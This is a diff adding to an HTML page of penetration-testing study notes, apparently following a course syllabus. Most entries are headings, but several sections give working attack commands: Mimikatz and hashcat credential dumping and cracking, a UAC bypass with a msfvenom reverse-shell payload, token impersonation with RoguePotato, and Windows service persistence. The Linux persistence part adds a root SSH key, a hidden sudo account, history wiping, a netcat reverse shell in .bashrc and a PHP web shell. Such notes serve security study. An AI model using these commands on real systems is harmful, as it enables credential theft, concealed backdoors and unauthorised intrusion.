+            <li><h3>Pass-the-Hash Attack</h3></li>
+                <p>using Mimikatz we can dump the NTLM Hashed. Using</p>
+                <p>RUn Mimikatz</p>
+                <p class="code">.\mimikatz.exe</p>
+                <p>Checking Privilages</p>
+                <p class="code">privilage::debug</p>
+                <p>Check There is clear text passwords</p>
+                <p class="code">sekurlsa::logonpasswords</p>
+                <p>SamDatabase Dump</p>
+                <p class="code">lsadump::sam</p>
+                <img src="images/SamDatabase.png" alt="">
+                <p>Dumping those Hashes</p>
+                <p class="code">lsadump::lsa /patch</p>
+                <p>In order to crack NTLM hash using hashcat</p>
+                <p class="code">hashcat -m 1000 2kj54h4kj534h5bj43bdbvbkjsvbhsvdkjbsvd /usr/share/wordlists/rockyou.txt</p>
+                <p class="code">hashcat -m 1000 2kj54h4kj534h5bj43bdbvbkjsvbhsvdkjbsvd /usr/share/wordlists/rockyou.txt --show</p>
+                <p>Advanced features search Golder Ticket using mimikatz <a href="https://www.youtube.com/watch?v=AZirvtZNIEw&list=PLBf0hzazHTGMoQ4B8dXy4kpPoo7ibemEm&index=5">reference</a></p>
+                <li><h3>Frequently Exploited Linux Services</h3></li>
+            <li><h3>Shellshock</h3></li>
+            <li><h3>Vulnerability Scanning with Nessus</h3></li>
+            <li><h3>Web Application Vulnerability Scanning with WMAP</h3></li>
+        </ol>
+    <h2>Auditing Fundamentals</h2>
+        <ol>
+            <li><h3>Overview of Security Auditing</h3></li>
+            <li><h3>Essential Terminology</h3></li>
+            <li><h3>Security Auditing Process / Lifecycle</h3></li>
+            <li><h3>Types of Security Audits</h3></li>
+            <li><h3>Security Auditing and Penetration Testing</h3></li>
+            <li><h3>Governance, Risk and Compliance (GRC)</h3></li>
+            <li><h3>Common Standards, Frameworks, and Guidelines</h3></li>
+            <li><h3>Phase 1 - Develop a Security Policy</h3></li>
+            <li><h3>Phase 2 - Security Auditing with Lynis</h3></li>
+            <li><h3>Phase 3 - Conduct Penetration Test</h3></li>
+        </ol>
+    <h2>System/Host Based Attacks</h2>
+        <ol>
+            <li><h3>Windows Vulnerabilities</h3></li>
+            <li><h3>Frequently Exploited Windows Services</h3></li>
+            <li><h3>Exploiting Windows IIS WebDAV</h3></li>
+            <li><h3>Exploiting WebDAV with DAVTest</h3></li>
+            <li><h3>Exploiting WebDAV with Metasploit</h3></li>
+            <li><h3>Exploiting SMB with PsExec</h3></li>
+            <li><h3>Exploiting Windows MS17-010 SMB Vulnerability (EternalBlue)</h3></li>
+            <li><h3>Exploiting RDP</h3></li>
+            <li><h3>Exploiting Windows CVE-2019-0708 RDP Vulnerability (BlueKeep)</h3></li>
+            <li><h3>Exploiting WinRM</h3></li>
+                <p>Windows Remote Management</p>
+                <p>port 5985</p>
+                <p>We can use Metasploit to brute force the credentials</p>
+                <p class="code">use auxiliary/scanner/winrm/winrm_login</p>
+                <p>We can now use evil-winrm to exploit</p>
+                <p class="code">evil-winrm -i 192.168.18.3 -u user -p pass</p>
+                <p>Using Mimikatz from metaspoit and dumping the hashes can be benifitial for PE</p>
+                <p class="code">sekurlsa::logonPasswords full</p>
+                <img src="images/mimikatz.png" alt="">
+                <p>If this error comes the solution is</p>
+                <p class="code">privilage::debug</p>
+            <li><h3>Windows Kernel Exploits</h3></li>
+            <li><h3>Bypassing UAC with UACMe</h3></li>
+                <p>We can also use UACME in meatasploit module search for bypassuac_injection_winsxs</p>
+                <p class="code">set payload winodws/x64/meterpreter/reverse_tcp
+                                set target Windows x64
+                </p>
+                <img src="images/UACme.png" alt="">
+                <p>MITRE ATT&CK</p>
+                <p>UAC - stands for User Account Control</p>
+                <p>It is to prevent the users </p>
+                <a href="https://github.com/hfiref0x/UACME/tree/master/Source/Akagi">Here is the Akagi or UACMe to download</a>
+                <p>but in order to use it we have to compile it then tranfer it over to the Target System</p>
+                <p>After compiling check the privs and check the user is on Administrative group in metasploit</p>
+                <p class="code">
+                    sysinfo
+                    getprivs
+                    getuid
+                    Shell
+                    	net user
+                    	net localgroup administrators
+
+                    ps
+                    pgrep lsass
+                    migrate 628
+
+                </p>
+                <p>After that create a meterpreter payload</p>
+                <p class="code">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.18.2 LPORT=4444 -f exe > shell.exe</p>
+                <p>After creating the payload start a multi handler by msfconsole or using a script</p>
+                <p class="code">
+                    echo "
+                    use multi/handler
+                    set payload windows/x64/meterpreter/reverse_tcp
+                    set LHOST 10.10.10.101
+                    set LPORT 4444
+                    run
+                    " > handler.rc
+
+                    msfconsole -r handler.rc
+                </p>
+                <p>Now upload the Akagi using the meterpreter already been set and then upload the payload</p>
+                <p>now open a shell and execute accagi using 33</p>
+                <p class="code">
+                    .\Akagi64.exe 33 C:\Users\IEUser\shell.exe
+                </p>
+                <p>After getting the shell the getuid shows same user with elecated privilages we can migrate into lsass process and be NT AUTHORITY SYSTEMS</p>
+            <li><h3>Access Token Impersonation</h3></li>
+                <p>
+                    Windows uses access tokens to represent the security context of processes.
+                    If a process has SeImpersonatePrivilege (“Impersonate a client after authentication”), it can adopt another user’s token — including high-privileged ones.
+                    Several built-in service accounts often have this privilege, making them useful targets for escalation.
+                </p>
+                <p>There are mainly 2 types of Tokens</p>
+                <p>IMpersonate Tokens - They are created by direct result of a noninteractive windows logon. Especially through specific system services or logons</p>
+                <p>Delegate Tokens - They are created through interactive logon through treditional login or through RDP</p>
+                <p>So in order to use this way you already should have a meterpreter session and the user should have a SeImpersonatePrivilege</p>
+                <p>If the user has SeImpersonatePrivilege then we can upload the RoguePotato.exe and try to impoersonate</p>
+                <p>First Run this command in kali to setup socat redirector to licten on a port and redirect it to the target ip on port 9999</p>
+                <p class="code">sudo socat tcp-listen:135,reuseaddr,fork tcp:target-ip:9999</p>
+                <p>Now create a Meterpreter payload using MsfVenom</p>
+                <p>start a reverse handler same as in UACME</p>
+                <p>Execute the payload using PSExec as use NT AUTHORITY SYSTEM</p>
+                <p class="code">.\PsExec64.exe -i -u "nt authority\local service" C:\Temp\reverse.exe</p>
+                <p>Now run another reverse shell for RoguePoteto to run</p>
+                <p>Create a new payload, set up a new handler and run the reverse shell using the RoguePoteto</p>
+                <p class="code">.\RoguePoteto.exe -r our-ip -e "C:\Temp\shell.exe" -l 9999</p>
+                <br>
+                <p>Another Way to impersonation is using metasploit module Incognito</p>
+                <p class="code">
+                    load Incognito
+                    list_tokens -u
+                    impersonate_token "NT AUTHORITY\SYSTEM"
+                </p>
+                <p>This will elavate the privilages</p>
+                <p>Now we can dump hashes using</p>
+                <p class="code">hashdump</p>
+                <p>also we can use Mimikatz using kiwi</p>
+                <p class="code">
+                    load kiwi
+                    lsa_dump_secrets
+                </p>
+                <p>We can check RDP is open or not if open fine or we can enable it using metasploit module search for rdp</p>
+                <p>We can RDP into the session using remmina</p>
+            <li><h3>Alternate Data Streams</h3></li>
+            <li><h3>Windows Password Hashes</h3></li>
+            <li><h3>Searching for Passwords in Windows Configuration Files</h3></li>
+            <li><h3>Dumping Hashes with Mimikatz</h3></li>
+            <li><h3>Windows Meterpreter Kiwi Extension</h3></li>
+            <li><h3>Pass-the-Hash Attacks</h3></li>
+            <li><h3>Frequently Exploited Linux Services</h3></li>
+            <li><h3>Exploiting Bash CVE-2014-6271 Vulnerability (Shellshock)</h3></li>
+            <li><h3>Shellshock</h3></li>
+            <li><h3>Exploiting FTP</h3></li>
+            <li><h3>ProFTP Recon: Basics</h3></li>
+            <li><h3>Exploiting SSH</h3></li>
+            <li><h3>Exploiting Samba</h3></li>
+            <li><h3>Linux Kernel Exploits</h3></li>
+            <li><h3>Exploiting Misconfigured Cron Jobs</h3></li>
+            <li><h3>Exploiting SUID Binaries</h3></li>
+            <li><h3>Dumping Linux Password Hashes</h3></li>
+        </ol>
+    <h2>Network Based Attacks</h2>
+        <ol>
+            <li><h3>Network Fundamentals</h3></li>
+            <li><h3>Firewall Detection and IDS Evasion</h3></li>
+            <li><h3>Network Enumeration</h3></li>
+            <li><h3>SMB and NetBIOS Enumeration</h3></li>
+            <li><h3>SNMP Enumeration</h3></li>
+            <li><h3>SMB Relay Attacks</h3></li>
+        </ol>
+    <h2>The MSF</h2>
+        <ol>
+            <li><h3>Metasploit Framework Architecture</h3></li>
+            <li><h3>Penetration Testing with Metasploit</h3></li>
+            <li><h3>MSFconsole Fundamentals</h3></li>
+            <li><h3>Port Scanning and Enumeration with Nmap</h3></li>
+            <li><h3>Importing Nmap Results into Metasploit</h3></li>
+            <li><h3>Port Scanning with Auxiliary Modules</h3></li>
+            <li><h3>FTP Enumeration</h3></li>
+            <li><h3>SMB Enumeration</h3></li>
+            <li><h3>Web Server Enumeration</h3></li>
+            <li><h3>Apache Enumeration</h3></li>
+            <li><h3>MySQL Enumeration</h3></li>
+            <li><h3>SSH Enumeration</h3></li>
+            <li><h3>SMTP Enumeration</h3></li>
+            <li><h3>Vulnerability Scanning with Metasploit</h3></li>
+            <li><h3>Vulnerability Scanning with Nessus</h3></li>
+            <li><h3>Web Application Vulnerability Scanning with WMAP</h3></li>
+            <li><h3>Generating Payloads with Msfvenom</h3></li>
+            <li><h3>Encoding Payloads with Msfvenom</h3></li>
+            <li><h3>Injecting Payloads into Windows Portable Executables</h3></li>
+            <li><h3>Automating Metasploit with Resource Scripts</h3></li>
+            <li><h3>Exploiting a Vulnerable HTTP File Server</h3></li>
+            <li><h3>Exploiting Windows MS17-010 SMB Vulnerability</h3></li>
+            <li><h3>Exploiting WinRM</h3></li>
+            <li><h3>Exploiting a Vulnerable Apache Tomcat Web Server</h3></li>
+            <li><h3>Exploiting a Vulnerable FTP Server</h3></li>
+            <li><h3>Exploiting Samba</h3></li>
+            <li><h3>Exploiting a Vulnerable SSH Server</h3></li>
+            <li><h3>Exploiting a Vulnerable SMTP Server</h3></li>
+            <li><h3>Meterpreter Fundamentals</h3></li>
+            <li><h3>Upgrading Command Shells to Meterpreter Shells</h3></li>
+                <p>One way is to use shell_to_meterpreter module in Metasploit</p>
+            <li><h3>Windows Post-Exploitation Modules</h3></li>
+            <li><h3>Windows Privilege Escalation: Bypassing UAC</h3></li>
+            <li><h3>Windows Privilege Escalation: Token Impersonation with Incognito</h3></li>
+            <li><h3>Dumping Hashes with Mimikatz</h3></li>
+            <li><h3>Pass-the-Hash with PsExec</h3></li>
+                <p>We can use psexec in kali using impacket-psexec</p>
+                <p class="code">impacket-psexec \\192.168.2.109 -u Administrator -p Password! cmd.exe</p>
+            <li><h3>Exploiting SMB with PsExec</h3></li>
+            <li><h3>Establishing Persistence on Windows</h3></li>
+                <p>We can use metasploit for maintainig persistance</p>
+                <p>You should already have a meterpreter Session for that</p>
+                <p>Metasploit has 11 modules for that</p>
+                <p class="code">search platform:windows persistence</p>
+                <p class="code">use exploit/windows/local/persistence_service</p>
+                <p class="code">set LHOST, LPORT, SERVICE_NAME, SESSION</p>
+                <p>Now the module generate and upload a executable service to the system, and whenever you want to connect you just have to set up a handler to connect to the same port</p>
+                <p class="code">
+                    echo "
+                    use multi/handler
+                    set payload windows/x64/meterpreter/reverse_tcp
+                    set LHOST 10.10.10.101
+                    set LPORT 4444
+                    run
+                    " > handler.rc
+
+                    msfconsole -r handler.rc
+                </p>
+                <li><h3>Enabling RDP</h3></li>
+            <li><h3>Windows Keylogging</h3></li>
+            <li><h3>Clearing Windows Event Logs</h3></li>
+            <li><h3>Pivoting</h3></li>
+                <p>Ater Exploiting the first machine using meterpreter check the next interface card and its ip</p>
+                <p class="code">run autoroute -s 192.179.17.2</p>
+                <p class="code">background</p>
+                <p class="code">use auxiliary/scanner/portscan/tcp</p>
+                <p class="code">set rhosts 192.179.17.2
+                                run
+                </p>
+            <li><h3>Linux Post-Exploitation Modules</h3></li>
+                <ul>
+                    <li>Local Accounts</li>
+                    <li>Exploiting SUID & SUDO Permissions</li>
+                    <li>Kernal Exploits</li>
+                </ul>
+                <img src="images/linux_post.png" alt="">
+                <p>Grep command for finding Password strings in linux</p>
+                <p class="code">grep --color=auto -rnw '/' -ie "PASSWORD" --color=always 2>/dev/null</p>
+                <p>Check for worpress folder in /var/www/html/wordpress</p>
+                <p>check for mysql and check the db</p>
+                <p><strong>Hash cracking using john the ripper</strong></p>
+                <p>Save the username and Hash in a file</p>
+                <p class="code">echo "steve:$kladclkdh87/ugdigufe/" > hash.txt</p>
+                <p class="code">sudo john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt</p>
+                <p>For SUdo privilage use LinEnum for eumarating information and check for any thing can be run with sudo without a password if so use <a href="https://gtfobins.org/">gtfobins.org</a> For any scripts to exploit that vulnerability</p>
+                <p>For Kernal Exploits use Linux-Exploit-Suggester and use the exploit the suggester gives</p>
+            <li><h3>Linux Privilege Escalation: Exploiting a Vulnerable Program</h3></li>
+            <li><h3>Privilege Escalation – Rootkit Scanner</h3></li>
+            <li><h3>Dumping Hashes with Hashcat</h3></li>
+            <li><h3>Establishing Persistence on Linux</h3></li>
+                <p><strong>What we will be covering</strong></p>
+                <ol>
+                    <p>What is persistance?</p>
+                        <img src="images/Linux_persistance.png" alt="">
+                    <li>Account Manipulation</li>
+                        <h4>MITRE ATT&CK Persistance</h4>
+                        <strong>SSH Key Based</strong>
+                        <p>We can use our SSH key to login by</p>
+                        <p>step 1: create a ssh key using ssh-keygen</p>
+                        <p>step 2: Check the configuration of the target sshd_config file. Check the password authentication is enabled etc</p>
+                        <p class="code">nano /etc/ssh/ssh_config</p>
+                        <p>step 3: Now copy our public key to tagets /root/.ssh/authorized_keys. If the file and folder is not there create these</p>
+                        <p>step 4: Now change the permissions</p>
+                        <p class="code">chmod 700 /root/.ssh
+                                        chmod 600 /root/.ssh/authorized_keys
+                        <p>step 5: We can now ssh into the machine without a password</p>
+                        <p>note: change the PermitRootLogin yes for login to root</p>
+                    <li>creating a privilaged local account</li>
+                        <p>Create a new user with privilaged access</p>
+                        <p class="code">useradd -m -s /bin/bash ftp</p>
+                        <p>View the /etc/passwd</p>
+                        <p>Now add it to the sudo group</p>
+                        <p class="code">usermod -aG sudo ftp</p>
+                        <p>check the user have been added to the group</p>
+                        <p class="code">groups ftp</p>
+                        <p>Now set password for user ftp</p>
+                        <p class="code">passwd ftp</p>
+                        <p>To clear the bash history</p>
+                        <p class="code">history -c ; cat /dev/null > /root/.bash_hostory</p>
+                    <li>UNIX shell configuration modification</li>
+                        <p>We can add a reverse shell script to .bashrc file so when the user login to the account we get a reverse shell</p>
+                        <p class="code">nc -e /bin/bash 1234 2>/dev/null &</p>
+                        <p>on our machine</p>
+                        <p class="code">nc -nvlp 1234</p>
+                    <li>Web shell/backdoor</li>
+                        <p>In order to create a webshell/backdoor the server should be a web server</p>
+                        <p>Create a php payload using msfvenom</p>
+                        <p class="code">msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.18.1 LPORT=4444 -e php/base64 -f raw > backup.php</p>
+                        <p>Because the payload is encrypted we need to add php tages in the payload</p>
+                        <img src="images/php_payload.png" alt="">
+                        <p>Upload the PHP file using webup, make it executable and access the file using the browser</p>
+                    <li>Cron Jobs</li>
+                        <p>We can add a cron job using crontab -e</p>
+                        <p>We can we the cron jobs using crontab -l</p>
+                        
+                </ol>
+            <li><h3>Port Scanning and Enumeration with Armitage</h3></li>
+            <li><h3>Exploitation and Post-Exploitation with Armitage</h3></li>
+        </ol>
+    <h2>Exploitation</h2>
+        <ol>
+            <li><h3>Banner Grabbing</h3></li>
+            <li><h3>Vulnerability Scanning with Nmap Scripts</h3></li>
+            <li><h3>Vulnerability Scanning with Metasploit</h3></li>
+            <li><h3>Searching for Publicly Available Exploits</h3></li>
+            <li><h3>Searching Exploits with SearchSploit</h3></li>
+            <li><h3>Fixing Exploits</h3></li>
+            <li><h3>Cross-Compiling Exploits</h3></li>
+            <li><h3>Netcat Fundamentals</h3></li>
+            <li><h3>Bind Shells</h3></li>
+            <li><h3>Reverse Shells</h3></li>
+            <li><h3>Reverse Shells Cheatsheet</h3></li>
+            <li><h3>The Metasploit Framework</h3></li>
+            <li><h3>PowerShell Empire</h3></li>
+            <li><h3>Windows Black Box Penetration Testing</h3></li>
+            <li><h3>Port Scanning and Enumeration</h3></li>
+            <li><h3>Targeting Microsoft IIS FTP</h3></li>
+            <li><h3>Targeting OpenSSH</h3></li>
+            <li><h3>Targeting SMB</h3></li>
+            <li><h3>Targeting MySQL Database Server</h3></li>
+            <li><h3>Linux Black Box Penetration Testing</h3></li>
+            <li><h3>Port Scanning and Enumeration - Linux</h3></li>
+            <li><h3>Targeting vsFTPd</h3></li>
+            <li><h3>Targeting PHP</h3></li>
+            <li><h3>Targeting SAMBA</h3></li>
+            <li><h3>AV Evasion with Shellter</h3></li>
+            <li><h3>Obfuscating PowerShell Code</h3></li>
+        </ol>
+    <h2>Post-Exploitation</h2>
+        <ol>
+            <li><h3>Introduction to Post-Exploitation</h3></li>
+            <li><h3>Post-Exploitation Methodology</h3></li>
+            <li><h3>Enumerating System Information -1 Windows</h3></li>
+            <li><h3>Enumerating Users and Groups - Windows</h3></li>
+            <li><h3>Enumerating Network Information - Windows</h3></li>
+            <li><h3>Enumerating Processes and Services</h3></li>
+            <li><h3>Automating Windows Local Enumeration</h3></li>
+            <li><h3>Enumerating System Information - Linux</h3></li>
+            <li><h3>Enumerating Users and Groups - Linux</h3></li>
+            <li><h3>Enumerating Network Information - Linux</h3></li>
+            <li><h3>Enumerating Processes and Cron Jobs</h3></li>
+            <li><h3>Automating Linux Local Enumeration</h3></li>
+            <li><h3>Setting Up a Web Server with Python</h3></li>
+            <li><h3>Transferring Files to Windows Targets</h3></li>
+            <li><h3>Transferring Files to Linux Targets</h3></li>
+            <li><h3>Upgrading Non-Interactive Shells</h3></li>
+            <li><h3>Identifying Windows Privilege Escalation Vulnerabilities</h3></li>
+            <li><h3>Windows Privilege Escalation</h3></li>
+            <li><h3>Linux Privilege Escalation - Weak Permissions</h3></li>
+            <li><h3>Linux Privilege Escalation - SUDO Privileges</h3></li>
+            <li><h3>Persistence via Services</h3></li>
+            <li><h3>Persistence via RDP</h3></li>
+            <li><h3>Persistence via SSH Keys</h3></li>
+            <li><h3>Persistence via Cron Jobs</h3></li>
+            <li><h3>Dumping and Cracking NTLM Hashes</h3></li>
+            <li><h3>Dumping and Cracking Linux Password Hashes</h3></li>
+            <li><h3>Pivoting</h3></li>
+            <li><h3>Clearing Your Tracks on Windows</h3></li>
+            <li><h3>Clearing Your Tracks on Linux</h3></li>
+        </ol>
+    <h2>Social Engineering</h2>
+        <ol>
+            <li><h3>Introduction to Social Engineering</h3></li>
+            <li><h3>Pretexting</h3></li>
+            <li><h3>Phishing with GoPhish</h3></li>
+        </ol>
+    <h2>Introducting to the Web and HTTP Protocol</h2>
+        <ol>
+            <li><h3>Introduction to Web Application Security</h3></li>
+            <li><h3>Web Application Security Testing</h3></li>
+            <li><h3>Common Web Application Threats and Risks</h3></li>
+            <li><h3>Web Application Architecture</h3></li>
+            <li><h3>Web Application Technologies</h3></li>
+            <li><h3>Introduction to HTTP</h3></li>
+            <li><h3>HTTP Requests</h3></li>
+            <li><h3>HTTP Responses</h3></li>
+            <li><h3>HTTP Basics Lab</h3></li>
+            <li><h3>HTTP Method Enumeration</h3></li>
+            <li><h3>HTTPS</h3></li>
+            <li><h3>Passive Crawling & Spidering with Burp Suite & OWASP ZAP</h3></li>
+        </ol>
+    <h2>Generative AI for Pentesters</h2>
+        <ol>
+            <li><h3>Understanding AI</h3></li>
+            <li><h3>The Role of AI in Cybersecurity</h3></li>
+            <li><h3>From Manual Workflows to AI-Assisted Operations</h3></li>
+            <li><h3>AI, ML, and LLMs Explained</h3></li>
+            <li><h3>Generative AI Concepts</h3></li>
+            <li><h3>Understanding Models and Tokens</h3></li>
+            <li><h3>Understanding Prompts &amp; Context</h3></li>
+            <li><h3>Understanding Inference in Generative AI and LLMs</h3></li>
+            <li><h3>Popular AI Tools and Frameworks for Security Professionals</h3></li>
+            <li><h3>Ethics, Limitations, and Responsible AI Use in Offensive Security</h3></li>
+            <li><h3>Prompt Engineering Fundamentals</h3></li>
+        </ol>
+
+    <h2>Addidtial INfo</h2>
+        <h3>HFS = Rejetto</h3>
+        <h3>Windows and Linux privilage escalation tools</h3>
+                <p class="code">WinPEAS, WinEnum, LinPEAS, LinEnum</p>
+            <p>We can also chech the windows Hotfixes using systeminfo in cmd or powershell to check latest patch update</p>
+            <p>We can use windows Exploit Suggester for identifing potential PE</p>
+                <p>Using windows-exploit-suggester.py</p>
+                <p>First save the systeminfo to a file and the run the module using</p>
+                <p class="code">./windows-exploit-suggester.py --update</p>
+                <p class="code">./windows-exploit-suggester.py -database 2024-04-08-mssb.xls --systeminfo ~/Desktop/windows7.txt</p>
+        <h3>Windows Local Enumeration</h3>
+            <ul>
+                <p>Commands CMD</p>
+                <li>whoami - user</li>
+                <li>whoami /priv - Listing Privilages of the user</li>
+                <p>SeImpersonatePrivilege - this is a privilage to PE</p>
+                <li>whoami /groups - these are the group associated with the user</li>
+                <li>net users - prints other users in the system</li>
+                <li>net user administrator - This will print the other user information</li>
+                <p>Important information is the Local Group Memberships *administrator - This means the user is in Administrator group</p>
+                <li>net localgroup - prints groups on the system</li>
+                <li>net localgroup "Remote Desktop Users" - To see the group members</li>
+                <li>systeminfo - used to print the system information</li>
+                <li>wmic qfe - This will list the all update installed Hotfixes</li>
+                <li>tasklist /SVC - It will list the runiing tasks</li>
+                <li>route print - to print the routing table</li>
+                <li>netstat -ano - This will print the open ports</li>
+                <li>sc query windefend - This will print the info of Windows Defender</li>
+                <li>netsh firewall show state - This will print the firewall info</li>
+            </ul>
+        <h3>Using CrackMapExec</h3>
+            <p class="code">cmedb or crackmapexec</p>
+        <h3>Certutil for downloading files to windows machine</h3>
+            <p class="code">certutil -urlcache -f http://ip/winPEASx64.exe</p>
+        <h3>Cross-Platform Compilation Tools and usage</h3>
+            <p>Install the dependencies</p>
+            <p class="code">sudo apt install mingw-w64 make cmake wine</p>
+    <h1>Reference</h1>
+    <ol>
+        <li><a href="https://infosecwriteups.com/a-beginners-guide-to-dns-reconnaissance-part-1-6cd9f502db7d">infosecwriteups.com</a></li>
+        <li><a href="https://cybelangel.com/blog/google-dorks-cheat-sheet-2026/">cybelangel.com</a></li>
+    </ol>
+</body>
+</html>
